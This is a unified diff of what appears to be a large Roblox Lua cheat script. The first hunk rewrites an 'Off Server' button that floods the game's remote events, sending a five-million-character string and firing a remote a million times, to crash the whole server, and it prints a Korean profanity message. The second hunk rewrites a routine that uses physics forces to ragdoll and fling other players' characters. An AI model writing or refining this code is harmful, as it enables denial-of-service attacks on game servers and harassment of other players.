@@ -38190,26 +38190,26 @@ local E0 = tbl15.Combat:AddRightTabbox("SERVER")
 --local SERVER = tbl15.Combat:AddRightGroupbox("SERVER SHUTDOWN", "spline")
 SST:AddDivider("Good bye Server")
 SST:AddButton({
-	Text = " Server-Shutdown",
-	DoubleClick = true,
-	Risky = true,
-	Func = function()
-		fn18("씨발! 너가 서버를 날렸어. 한국섭이라면 블랙리스트가 될거야", "ALPHA", nil, 6)
+			Text = "Off Server",
+            DoubleClick = true,
+			Risky = true,
+			Tooltip = "Tries to take the whole server down (extreme)",
+			Func = function()
+                fn18("씨발! 너가 서버를 날렸어. 한국섭이라면 블랙리스트가 될거야", "ALPHA", nil, 6)
 
-		local RS = game:GetService("ReplicatedStorage")
-		local Event1 = RS:WaitForChild("DataEvents"):WaitForChild("UpdateTexturesChoice")
-		Event1:FireServer(("ALPHA"):rep(1e6))
+				local repStorage = game:GetService("ReplicatedStorage")
+				local updTextures = repStorage:WaitForChild("DataEvents"):WaitForChild("UpdateTexturesChoice")
 
-		task.wait()
+				updTextures:FireServer(string.rep("A", 5000000))
 
-		local Event = RS:WaitForChild("DataEvents"):WaitForChild("DataRemoteEvent")
-		Event:FireServer(("AAA"):rep(1))
+				local dataRemote = repStorage.DataEvents:WaitForChild("DataRemoteEvent")
 
-		for i = 1, 1e6 do
-			Event:FireServer()
-		end
-	end,
-})
+				for _ = 1, 1000000 do
+					dataRemote:FireServer()
+				end
+			end,
+		})
+
 
 PS = game:GetService("Players")
 W = game:GetService("Workspace")
@@ -48964,109 +48964,58 @@ do
 		return ("%s%s (@%s)"):format(plr.DisplayName, arg2 and "\n" or "", plr.Name)
 	end
 
-	api2.Ragdoll2 = function(arg)
-	if not arg or not arg.Parent or sharedState2.States2.Ragdolling2 then
-		return
-	end
-	local head = arg:FindFirstChild("Head")
-	local torso = head and arg:FindFirstChild("Torso")
-	local humanoid = torso and arg:FindFirstChild("Humanoid")
-	humanoid = humanoid and humanoid:FindFirstChild("Ragdolled")
-
-	if humanoid and humanoid.Value == false then
-		sharedState2.States2.Ragdolling2 = true
-		local ragdollRSC = toysFolder2:FindFirstChild("RagdollRSC2") or api2.SpawnToy2("PalletLightBrown")
-		local soundPart = ragdollRSC and ragdollRSC:WaitForChild("SoundPart", 0.5)
-		local main = soundPart and ragdollRSC:WaitForChild("Main", 0.5)
-		if not main or not api2.SNO2(soundPart) then
-			sharedState2.States2.Ragdolling2 = false
-			return api2.DestroyToy2(ragdollRSC)
-		end
-		ragdollRSC.Name = "RagdollRSC2"
-
-		local function forceShowPallet2()
-			for _, child in ipairs(ragdollRSC:GetDescendants()) do
-				if child:IsA("BasePart") then
-					if child.Name ~= "SoundPart" then
-						child.Transparency = 0
-						child.LocalTransparencyModifier = 0
+	
+		api.Ragdoll = function(arg)
+					if not arg or not arg.Parent or sharedState.States.Ragdolling then
+						return
 					end
-				elseif child:IsA("Decal") or child:IsA("Texture") then
-					child.Transparency = 0
+					local head = arg:FindFirstChild("Head")
+					local torso = head and arg:FindFirstChild("Torso")
+					local humanoid = torso and arg:FindFirstChild("Humanoid")
+					humanoid = humanoid and humanoid:FindFirstChild("Ragdolled")
+
+					if humanoid and humanoid.Value == false then
+						sharedState.States.Ragdolling = true
+						local ragdollRSC = toysFolder:FindFirstChild("RagdollRSC") or api.SpawnToy("PalletLightBrown")
+						local soundPart = ragdollRSC and ragdollRSC:WaitForChild("SoundPart", 0.5)
+						local main = soundPart and ragdollRSC:WaitForChild("Main", 0.5)
+						if not main or not api.SNO(soundPart) then
+							sharedState.States.Ragdolling = false
+							return api.DestroyToy(ragdollRSC)
+						end
+						ragdollRSC.Name = "RagdollRSC"
+
+						for _, child in pairs(ragdollRSC:GetChildren()) do
+							if child:IsA("BasePart") then
+								child.CanCollide = false
+							end
+						end
+
+						if not main:FindFirstChild("RagdollBP") then
+							local bodyPosition = Instance.new("BodyPosition")
+							bodyPosition.Name = "RagdollBP"
+							bodyPosition.D = 1500
+							bodyPosition.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+							bodyPosition.Position = Vector3.new(0, 100000, 0)
+							bodyPosition.Parent = main
+						end
+
+						local now3 = tick()
+
+						while true do
+							soundPart.Position = torso.Position
+							soundPart.Velocity = Vector3.new(0, -10, 0)
+							task.wait()
+							if not (humanoid.Value or not main.Parent or not arg.Parent or not head:FindFirstChild("PartOwner") or tick() - now3 > 0.5) then
+								continue
+							end
+							break
+						end
+
+						sharedState.States.Ragdolling = false
+						return humanoid.Value
+					end
 				end
-			end
-		end
-
-		for _, child in pairs(ragdollRSC:GetChildren()) do
-			if child:IsA("BasePart") then
-				child.CanCollide = false
-				child.CanTouch = true
-			end
-		end
-		forceShowPallet2()
-
-		local ragdollBP = main:FindFirstChild("RagdollBP2")
-		if not ragdollBP then
-			ragdollBP = Instance.new("BodyPosition")
-			ragdollBP.Name = "RagdollBP2"
-			ragdollBP.D = 1500
-			ragdollBP.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
-			ragdollBP.Position = Vector3.new(0, 100000, 0)
-			ragdollBP.Parent = main
-		end
-		ragdollBP.MaxForce = Vector3.zero
-
-		local ragdollBG = main:FindFirstChild("RagdollBG2")
-		if not ragdollBG then
-			ragdollBG = Instance.new("BodyGyro")
-			ragdollBG.Name = "RagdollBG2"
-			ragdollBG.Parent = main
-		end
-		ragdollBG.MaxTorque = Vector3.new(math.huge, math.huge, math.huge)
-		ragdollBG.P = 100000
-		ragdollBG.D = 1000
-		ragdollBG.CFrame = CFrame.identity
-
-		local now3 = tick()
-		local toggle = -1
-
-		while true do
-			for _ = 1, 8 do
-				if humanoid.Value or not main.Parent or not soundPart.Parent or not arg.Parent or not torso.Parent or not head:FindFirstChild("PartOwner") then
-					break
-				end
-				forceShowPallet2()
-				toggle = -toggle
-				local targetPos = (api2.PredictCFrame2 and api2.PredictCFrame2(torso) or torso.CFrame).Position
-				local yOffset = toggle > 0 and 1.6 or 0.15
-				local fixedCf = CFrame.new(targetPos + Vector3.new(0, yOffset, 0))
-
-				ragdollRSC:PivotTo(fixedCf)
-				soundPart.CFrame = fixedCf
-				soundPart.AssemblyLinearVelocity = Vector3.new(0, toggle > 0 and 260 or -180, 0)
-				soundPart.AssemblyAngularVelocity = Vector3.zero
-				main.AssemblyAngularVelocity = Vector3.zero
-				RunService.Heartbeat:Wait()
-			end
-			if humanoid.Value or not main.Parent or not arg.Parent or not head:FindFirstChild("PartOwner") or tick() - now3 > 0.5 then
-				break
-			end
-			RunService.Heartbeat:Wait()
-		end
-
-		if ragdollBP and ragdollBP.Parent and soundPart and soundPart.Parent then
-			soundPart.AssemblyLinearVelocity = Vector3.zero
-			soundPart.AssemblyAngularVelocity = Vector3.zero
-			main.AssemblyLinearVelocity = Vector3.zero
-			main.AssemblyAngularVelocity = Vector3.zero
-			ragdollBP.Position = Vector3.new(0, 100000, 0)
-			ragdollBP.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
-		end
-
-		sharedState2.States2.Ragdolling2 = false
-		return humanoid.Value
-	end
-end
 
 	api2.RemoveSticky2 = function(arg, arg2)
 		if not arg or not arg.Parent then
